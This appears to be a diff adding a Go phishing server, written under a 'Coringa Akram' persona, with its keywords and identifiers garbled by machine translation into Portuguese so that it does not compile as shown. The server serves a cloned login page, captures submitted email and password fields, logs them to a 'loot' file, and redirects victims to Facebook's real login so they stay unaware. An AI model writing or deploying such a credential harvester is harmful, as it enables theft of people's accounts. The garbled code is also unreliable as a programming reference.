@@ -1,0 +1,43 @@
+pacote principal
+
+importar (
+    "fmt"
+    "io/ioutil"
+    "rede/http"
+    "os"
+)
+
+// O Coringa Akram não pede permissão, ele captura!
+manipulador de funções (w http.ResponseWriter, r *http.Request) {
+    se r.Método == "POST" {
+        // Capturando como credenciais do tolo
+        erro:= r.ParseForm()
+        se errar!= nulo {
+            fmt.Println("Erro ao processar a isca:", err)
+        }
+
+ nome de uso:= r.FormValue("e-mail") // ou 'usuário' dependendo do HTML
+ senha:= r.FormValue("passar")  // ou 'senha'
+
+ dados:= fmt.Sprintf("Vítima Capturada! -> Usuário: %s | Senha: %s\n", nome de usuário, senha)
+ fmt.Imprimir(dados)
+
+        // Salvando como chaves do reino em um arquivo local
+ f, _ := os.OpenFile("saque.txt", os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0644)
+ f.WriteString(dados)
+ f.Fechar()
+
+        // Redirecionando a vítima para o site real para ela não desconfiar
+ http.Redirecionar(w, r, "https://www.facebook.com/login", http.StatusEncontrado)
+ } outro {
+        // Servir uma página de phishing (o HTML clonado)
+        http.ServeFile(w, r, "index.html")
+    }
+}
+
+função principal() {
+    fmt.Println("🃏 Servidor do Coringa Akram Iniciado... Aguardando pinos!")
+    http.HandleFunc("/", manipulador)
+    // Rodando na porta 8080
+    http.ListenAndServe(":8080", nulo)
+}
